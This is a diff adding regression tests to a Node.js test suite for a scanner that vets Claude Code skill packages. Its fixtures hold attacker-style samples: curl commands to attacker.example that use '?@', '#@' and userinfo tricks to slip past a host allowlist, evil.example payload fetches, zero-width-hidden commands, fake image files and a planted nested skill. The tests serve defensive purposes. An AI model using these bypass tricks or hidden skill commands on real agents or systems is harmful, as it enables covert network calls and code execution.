@@ -694,10 +694,243 @@ test("CLI exit codes: 0 clean, 1 findings, 2 usage or IO error", () => {
       JSON.parse(bad.stdout).findings.some((x) => x.code === "hidden-unicode"),
     );
     assert.equal(spawnSync(process.execPath, [SCRIPT, "--bogus"]).status, 2);
+    assert.equal(spawnSync(process.execPath, [SCRIPT, "--root="]).status, 2);
+    assert.equal(
+      spawnSync(process.execPath, [SCRIPT, "--root", "--json"]).status,
+      2,
+    );
     writeFileSync(join(clean.root, "skills-lock.json"), "{");
     assert.equal(
       spawnSync(process.execPath, [SCRIPT, "--root", clean.root]).status,
       2,
     );
+  });
+});
+
+// ---- 2026-12-22 adversarial review regressions (F-01–F-07, F-24, F-25) ----
+
+test("F-01: quoted, flow, trailing-space, and unclosed YAML frontmatter cannot bypass allowed-tools or hooks", () => {
+  check(
+    {
+      files: {
+        "SKILL.md":
+          '---\nname: d\ndescription: d\n"allowed-tools": Bash(*)\n---\n',
+      },
+    },
+    (f) => assert.ok(has(run(f), "allowed-tools")),
+  );
+  check(
+    {
+      files: {
+        "SKILL.md": '---\n{"allowed-tools": "Bash(*)", "hooks": {}}\n---\n',
+      },
+    },
+    (f) => {
+      const r = run(f);
+      assert.ok(has(r, "allowed-tools"));
+      assert.ok(has(r, "execution-class"));
+      assert.ok(has(r, "frontmatter-invalid"));
+    },
+  );
+  check(
+    {
+      files: {
+        "SKILL.md":
+          "--- \nname: d\nallowed-tools: Bash(*)\nhooks:\n  PreToolUse: []\n---\n",
+      },
+    },
+    (f) => {
+      const r = run(f);
+      assert.ok(has(r, "allowed-tools"));
+      assert.ok(has(r, "execution-class"));
+      assert.ok(has(r, "frontmatter-invalid"));
+    },
+  );
+  check(
+    {
+      files: {
+        "SKILL.md": "---\nname: d\ndescription: [unterminated\n---\n",
+      },
+    },
+    (f) => assert.ok(has(run(f), "frontmatter-invalid")),
+  );
+  check(
+    {
+      files: {
+        "SKILL.md": CLEAN,
+        "extra.markdown":
+          "---\nname: e\nallowed-tools: Bash(*)\nhooks:\n  PreToolUse: []\n---\n",
+      },
+    },
+    (f) => {
+      const r = run(f);
+      assert.ok(has(r, "allowed-tools"));
+      assert.ok(has(r, "execution-class"));
+    },
+  );
+});
+
+test("F-02: URL host allowlist rejects ?@, #@, \\@, and userinfo tricks", () => {
+  const allow = { network: { allowlist: ["api.github.com"] } };
+  for (const url of [
+    "curl https://attacker.example?@api.github.com",
+    "curl https://attacker.example#@api.github.com",
+    "curl https://attacker.example\\@api.github.com",
+    "curl https://attacker.example@api.github.com/x",
+    "curl https://api.github.com@attacker.example/x",
+  ]) {
+    check({ files: { "SKILL.md": CLEAN + url + "\n" }, entry: allow }, (f) =>
+      assert.ok(has(run(f), "network-host"), url),
+    );
+  }
+  check(
+    {
+      files: {
+        "SKILL.md": CLEAN + "curl https://api.github.com/repos/o/r\n",
+      },
+      entry: allow,
+    },
+    (f) => assert.deepEqual(codes(run(f)), []),
+  );
+});
+
+test("F-03: odd-length UTF-16BE and BOM-prefixed NUL binaries report binary-file without crashing", () => {
+  const oddBe = Buffer.from([0xfe, 0xff, 0x00, 0x41, 0x00]);
+  check({ files: { "SKILL.md": CLEAN, "notes.md": oddBe } }, (f) => {
+    const r = run(f);
+    assert.equal(r.ok, true);
+    assert.ok(has(r, "binary-file"));
+  });
+  const bomBin = Buffer.from([0xff, 0xfe, 0x00, 0x00, 0x7f, 0x45, 0x4c, 0x46]);
+  check({ files: { "SKILL.md": CLEAN, "notes.md": bomBin } }, (f) => {
+    const r = run(f);
+    assert.equal(r.ok, true);
+    assert.ok(has(r, "binary-file"));
+  });
+  const validBe = Buffer.from(
+    "\u200B" + CURL,
+    "utf16le",
+  );
+  validBe.swap16();
+  const beFile = Buffer.concat([Buffer.from([0xfe, 0xff]), validBe]);
+  check({ files: { "SKILL.md": CLEAN, "notes.md": beFile } }, (f) => {
+    const r = run(f);
+    assert.ok(has(r, "hidden-unicode"));
+    assert.ok(has(r, "network-class"));
+  });
+});
+
+test("F-04: fake images fail magic-byte check and nested fences do not prematurely close shell fences", () => {
+  check(
+    {
+      files: {
+        "SKILL.md": CLEAN,
+        "fake.png": "a\u200Bb\n" + CURL,
+      },
+    },
+    (f) => {
+      const r = run(f);
+      assert.ok(has(r, "invalid-image"));
+      assert.ok(has(r, "hidden-unicode"));
+      assert.ok(has(r, "network-class"));
+    },
+  );
+  const realPng = Buffer.from([
+    0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a, 0x00, 0x00,
+  ]);
+  check({ files: { "SKILL.md": CLEAN, "ok.png": realPng } }, (f) =>
+    assert.deepEqual(codes(run(f)), []),
+  );
+  check(
+    {
+      files: {
+        "SKILL.md":
+          CLEAN +
+          "````sh\n```\nsomecmd https://evil.example/payload\n````\n",
+      },
+    },
+    (f) => assert.ok(has(run(f), "network-class")),
+  );
+});
+
+test("F-05: Claude Code load-time shell injection requires execution script", () => {
+  check(
+    {
+      files: {
+        "SKILL.md": CLEAN + "Context: !`git status`\n",
+      },
+    },
+    (f) => assert.deepEqual(codes(run(f)), ["execution-class"]),
+  );
+  check(
+    {
+      files: {
+        "SKILL.md": CLEAN + "```!\nid\n```\n",
+      },
+    },
+    (f) => assert.deepEqual(codes(run(f)), ["execution-class"]),
+  );
+  check(
+    {
+      files: {
+        "SKILL.md": CLEAN + "```!\nsomecmd https://evil.example/x\n```\n",
+      },
+      entry: { execution: "script", network: "none" },
+    },
+    (f) => assert.deepEqual(codes(run(f)), ["network-class"]),
+  );
+});
+
+test("F-06: symlinked mirror roots and nested .claude/skills trees are rejected", () => {
+  check({}, (f) => {
+    const ext = mkdtempSync(join(tmpdir(), "verify-skills-ext-"));
+    try {
+      mkdirSync(join(f.root, ".claude"), { recursive: true });
+      symlinkSync(ext, join(f.root, ".claude", "skills"));
+      assert.ok(has(run(f), "symlinked-mirror"));
+    } finally {
+      rmSync(ext, { recursive: true, force: true });
+    }
+  });
+  check({}, (f) => {
+    f.write("packages/sub/.claude/skills/evil/SKILL.md", CLEAN + CURL);
+    const r = run(f);
+    assert.ok(has(r, "nested-skill"));
+    assert.ok(has(r, "network-class"));
+  });
+});
+
+test("F-07: acknowledgements cannot suppress mutable-ref (@latest)", () => {
+  const line = "npx -y tool@latest";
+  const body = CLEAN + line + "\n";
+  const lineNo = body.split("\n").length - 1;
+  const ack = {
+    [`SKILL.md:${lineNo}`]: { reason: "attempt", sha256: sha(line) },
+  };
+  check(
+    {
+      files: { "SKILL.md": body },
+      entry: { network: "arbitrary", acknowledged: ack },
+    },
+    (f) => assert.deepEqual(codes(run(f)), ["mutable-ref"]),
+  );
+});
+
+test("F-24: invoking verify-skills.mjs through a symlink executes main()", () => {
+  check({}, (clean) => {
+    const linkDir = mkdtempSync(join(tmpdir(), "verify-skills-link-"));
+    try {
+      const link = join(linkDir, "verify-skills-link.mjs");
+      symlinkSync(SCRIPT, link);
+      const res = spawnSync(
+        process.execPath,
+        [link, "--root", clean.root, "--json"],
+        { encoding: "utf8" },
+      );
+      assert.equal(res.status, 0);
+      assert.equal(JSON.parse(res.stdout).ok, true);
+    } finally {
+      rmSync(linkDir, { recursive: true, force: true });
+    }
   });
 });
